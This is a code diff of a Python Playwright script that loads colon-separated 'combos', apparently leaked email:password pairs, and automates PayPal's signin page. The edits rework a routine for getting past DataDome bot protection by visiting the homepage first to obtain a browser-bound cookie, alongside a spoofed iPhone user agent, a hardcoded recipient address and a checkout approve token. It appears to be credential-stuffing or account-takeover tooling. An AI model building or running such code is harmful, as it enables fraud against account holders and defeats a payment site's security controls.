@@ -4,7 +4,7 @@ IPHONE = {'user_agent':'Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) A
 RECIP='support@yanobeauty.com'
 APPROVE_TOKEN='EC-2G374777G16239606'
 combos=[l.strip() for l in open('i30475/test.txt') if ':' in l and not l.startswith('#')]
-MAX=min(len(combos),8)
+MAX=min(len(combos),4)
 
 def dd_session():
     cj=http.cookiejar.CookieJar()
@@ -120,23 +120,27 @@ async def dd_via_ctx(ctx,pg):
 EMAIL='input#email,input[name=email],input[type=email]'
 
 async def pass_dd(ctx,pg,tag):
-    for att in range(3):
-        try: await pg.goto('https://www.paypal.com/signin?country.x=US&locale.x=en_US',wait_until='domcontentloaded',timeout=60000)
-        except Exception as ex: print('goto',repr(ex)[:60],flush=True)
-        for rd in range(22):
-            try:
-                if await pg.query_selector(EMAIL): print(f'[{tag}] EMAILBOX att{att} rd{rd}',flush=True); return True
-            except Exception: pass
-            if rd in (2,7,13):
+    # natural user path: homepage first (lets DataDome JS set a browser-bound cookie), then signin
+    for url,tag2 in [('https://www.paypal.com/us/home','home'),('https://www.paypal.com/signin?country.x=US&locale.x=en_US','signin')]:
+        for att in range(2):
+            try: await pg.goto(url,wait_until='domcontentloaded',timeout=60000)
+            except Exception as ex: print('goto',repr(ex)[:60],flush=True)
+            for rd in range(16):
+                try: b=await pg.inner_text('body')
+                except Exception: b=''
                 try:
-                    b=await pg.query_selector('#ads-dd-captcha button[type=submit], #ads-dd-captcha input[type=submit]')
-                    if b:
-                        await b.click(timeout=2500); print(f'[{tag}] ddsubmit att{att} rd{rd}',flush=True)
+                    if await pg.query_selector(EMAIL): print(f'[{tag}] EMAILBOX {tag2} att{att} rd{rd}',flush=True); return True
                 except Exception: pass
+                if rd==3:
+                    try:
+                        html=await pg.content()
+                        print(f'[{tag}] {tag2} len{len(b)} html{len(html)} ::',html[:300].replace(chr(10),' '),flush=True)
+                        await pg.screenshot(path=f'i30475/shot_{tag2}_{att}.png')
+                    except Exception as ex: print('diag',repr(ex)[:50],flush=True)
+                await pg.wait_for_timeout(1800)
+            try: await pg.reload(wait_until='domcontentloaded',timeout=45000)
+            except Exception: pass
             await pg.wait_for_timeout(1500)
-        try: await pg.reload(wait_until='domcontentloaded',timeout=45000)
-        except Exception: pass
-        await pg.wait_for_timeout(2000)
     try: return bool(await pg.query_selector(EMAIL))
     except Exception: return False
 
